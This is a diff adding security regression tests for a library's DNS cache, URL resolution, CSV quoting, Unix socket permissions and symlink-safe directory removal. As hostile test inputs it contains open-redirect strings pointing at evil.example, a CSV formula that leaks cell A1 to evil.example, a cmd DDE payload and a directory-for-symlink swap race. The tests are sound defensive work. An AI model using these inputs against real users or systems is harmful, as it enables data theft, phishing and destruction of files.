@@ -1,0 +1,170 @@
+// Answers, references, fields and files a client picks: a DNS cache filled through
+// one's own name server, a redirect target a browser reads differently, a CSV field
+// that is a formula, a socket the umask leaves open, and a directory swapped for a
+// link while it is removed (issues #125, #127, #131, #132 and #134).
+import "std"
+import "std/net"
+
+%{
+#include <sys/syscall.h>
+%}
+
+// Swaps two names at once (renameat2 RENAME_EXCHANGE), as an attacker flips a
+// directory and a link.
+fn exchange(a: string, b: string) { %{ syscall(SYS_renameat2, AT_FDCWD, a, AT_FDCWD, b, 2); %}; }
+
+// The fake name server's answer to `q`: one TXT record of `size` bytes.
+fn txtAnswer(q: Bytes, size: int) -> Bytes {
+    let pos = 12
+    while (q.get(pos) != 0) { pos += 1 + q.get(pos) }
+    pos += 5
+    let b = new Bytes()
+    b.append(q.slice(0, 2))
+    b.appendUint(0x8180, 2).appendUint(1, 2).appendUint(1, 2).appendUint(0, 2).appendUint(0, 2)
+    b.append(q.slice(12, pos))
+    let rdata = new Bytes()
+    let left = size
+    while (left > 0) {
+        let n = left > 200 ? 200 : left
+        rdata.appendByte(n).appendString(Str.repeat("t", n))
+        left -= n
+    }
+    b.appendUint(0xc00c, 2).appendUint(16, 2).appendUint(1, 2).appendUint(300, 4).appendUint(rdata.size() as long, 2).append(rdata)
+    return b
+}
+
+test "the DNS cache keeps at most its limits of names and bytes (issue #125)" {
+    let udp = UdpSocket.bind("127.0.0.1", 0)
+    let asked = new AtomicInt(0)
+    let server = Thread.spawn(fn() {
+        while (true) {
+            let p = udp.receive()
+            if (p.data.size() < 12) { return }
+            asked.add(1)
+            udp.sendBytesTo(p.host(), p.port(), txtAnswer(p.data, 300))
+        }
+    })
+    let dns = new DnsResolver(["127.0.0.1:${udp.port()}"]).timeoutMs(3000).cacheLimits(20, 65536 as long)
+    for (i in 0..100) { assertEq(dns.lookup("n${i}.attacker.test", "TXT").size(), 1) }
+    assertEq(dns.cacheSize(), 20)                        // the oldest names went first
+    let before = asked.get()
+    dns.lookup("n99.attacker.test", "TXT")               // a recent name is still cached
+    assertEq(asked.get(), before)
+    dns.lookup("n0.attacker.test", "TXT")                // the first one was dropped
+    assertEq(asked.get(), before + 1)
+    // an answer bigger than a sixteenth of the byte limit is never kept
+    dns.cacheLimits(20, 4096 as long)
+    assert(dns.cacheSize() <= 20)
+    dns.clearCache()
+    for (i in 0..5) { dns.lookup("big${i}.attacker.test", "TXT") }
+    assertEq(dns.cacheSize(), 0)
+    // a bytes limit holds as well as the count
+    dns.cacheLimits(1000, 16384 as long)
+    for (i in 0..200) { dns.lookup("m${i}.attacker.test", "TXT") }
+    assert(dns.cacheSize() < 40)
+    assert(dns.cacheSize() > 10)
+    let poke = UdpSocket.bind("127.0.0.1", 0)
+    poke.sendTo("127.0.0.1", udp.port(), "x")
+    poke.close()
+    server.join()
+    udp.close()
+}
+
+test "Url.resolve reads a reference as a browser does (issue #127)" {
+    let base = Url.parse("https://bank.example/login")
+    for (r in ["/\\evil.example/signin", "\\/evil.example", "\\\\evil.example", "/\t/evil.example", "\t//evil.example", "/\n/evil.example"]) {
+        let u = base.resolve(r)
+        assertEq(u.host, "evil.example")
+        assertEq(base.isSameOrigin(r), false)
+    }
+    assertEq(base.isSameOrigin("/\\/evil.example"), false)     // "///evil.example": refused
+    assertEq(base.isSameOrigin("/a\u{1}b"), false)
+    assertEq(base.isSameOrigin("//evil.example/"), false)
+    assertEq(base.isSameOrigin("http://bank.example/"), false)  // another scheme
+    assertEq(base.isSameOrigin("https://bank.example:8443/"), false)
+    // ordinary references are unchanged
+    assertEq(base.resolve("/account?next=/x").toString(), "https://bank.example/account?next=/x")
+    assertEq(base.resolve("settings").toString(), "https://bank.example/settings")
+    assertEq(base.resolve("?q=a\\b").toString(), "https://bank.example/login?q=a\\b")
+    assertEq(base.resolve(" /ok ").toString(), "https://bank.example/ok")
+    assert(base.isSameOrigin("/account"))
+    assert(base.isSameOrigin("https://BANK.example/x"))
+}
+
+test "Csv output does not run as a spreadsheet formula (issue #131)" {
+    assertEq(Csv.quote("=HYPERLINK(\"http://evil.example/?x=\"&A1,\"Click\")"),
+        "\"'=HYPERLINK(\"\"http://evil.example/?x=\"\"&A1,\"\"Click\"\")\"")
+    assertEq(Csv.quote("+cmd|' /C calc'!A0"), "'+cmd|' /C calc'!A0")
+    assertEq(Csv.quote("@SUM(A1:A9)"), "'@SUM(A1:A9)")
+    assertEq(Csv.quote("-2+3"), "'-2+3")
+    assertEq(Csv.quote("\tx"), "'\tx")
+    // numbers and ordinary text are written as before
+    for (f in ["-12", "+3.5", "-1e5", "-.5", "plain", "1-2", ""]) { assertEq(Csv.quote(f), f) }
+    let rows = Csv.parse("name,total\nada,-4\n")
+    rows[1][0] = "=1+1"
+    assertEq(Csv.format(rows), "name,total\n'=1+1,-4\n")
+    assertEq(Csv.formatRaw(rows, ","), "name,total\n=1+1,-4\n")
+    assertEq(Csv.quoteRaw("=1", ","), "=1")
+}
+
+test "a Unix socket is only this user's, whatever the umask (issue #132)" {
+    let dir = Dir.temp() + "/grav-sock-" + Hash.randomToken(6)
+    Dir.create(dir)
+    let old = %{ umask(0) %} as int                       // the root and container default
+    let path = dir + "/a.sock"
+    let l = UnixSocket.listen(path)
+    assertEq(new File(path).mode(), 0o600)
+    l.close()
+    let shared = UnixSocket.listen(dir + "/b.sock", 0o660)
+    assertEq(new File(dir + "/b.sock").mode(), 0o660)
+    shared.close()
+    %{ umask((mode_t)old); %};
+    Dir.removeAll(dir)
+}
+
+test "Dir.removeAll never follows a link, given or swapped in (issue #134)" {
+    let base = Dir.temp() + "/grav-rm-" + Hash.randomToken(6)
+    Dir.create(base)
+    Dir.create(base + "/keep")
+    new File(base + "/keep/precious").write("x")
+    Dir.create(base + "/t")
+    Dir.create(base + "/t/a")
+    Dir.create(base + "/t/a/b")
+    new File(base + "/t/a/b/f").write("1")
+    let link = base + "/t/link"
+    %{ symlink("../keep", link); %};
+    let dangling = base + "/t/dangling"
+    %{ symlink("/nonexistent-grav", dangling); %};
+    assert(Dir.removeAll(base + "/t"))
+    assertEq(Dir.exists(base + "/t"), false)
+    assert(new File(base + "/keep/precious").exists())
+    let top = base + "/top"
+    %{ symlink("keep", top); %};
+    assert(Dir.removeAll(top))                          // the link, not what it points to
+    assert(new File(base + "/keep/precious").exists())
+    assertEq(Dir.removeAll(base + "/missing"), false)
+    // a directory swapped for a link while it is removed: its target is untouched
+    // (renameat2 RENAME_EXCHANGE flips them from another thread)
+    let lost = 0
+    for (round in 0..150) {
+        Dir.create(base + "/t")
+        Dir.create(base + "/t/a")
+        for (i in 0..5) { new File(base + "/t/a/f${i}").write("1") }
+        let b = base + "/t/b"
+        %{ symlink("../keep", b); %};
+        let ta = base + "/t/a"
+        let stop = new AtomicInt(0)
+        let flipper = Thread.spawn(fn() {
+            while (stop.get() == 0) {
+                exchange(ta, b)
+            }
+        })
+        Dir.removeAll(base + "/t")
+        stop.set(1)
+        flipper.join()
+        if (!new File(base + "/keep/precious").exists()) { lost += 1; new File(base + "/keep/precious").write("x") }
+        Dir.removeAll(base + "/t")
+    }
+    assertEq(lost, 0)
+    assert(Dir.removeAll(base))
+}
